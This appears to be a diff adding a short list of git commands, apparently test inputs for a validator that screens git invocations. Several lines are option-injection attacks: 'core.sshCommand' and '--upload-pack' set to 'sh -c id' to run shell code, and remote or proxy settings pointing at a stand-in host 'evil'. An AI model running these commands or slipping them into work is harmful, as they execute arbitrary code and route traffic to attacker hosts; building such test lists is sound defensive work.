@@ -1,0 +1,6 @@
+git submodule update
+git archive --remote=ssh://evil/x HEAD
+git log
+git -c core.sshCommand='sh -c id' ls-remote x
+git -c http.proxy=http://evil ls-remote origin
+git ls-remote --upload-pack='sh -c id' x
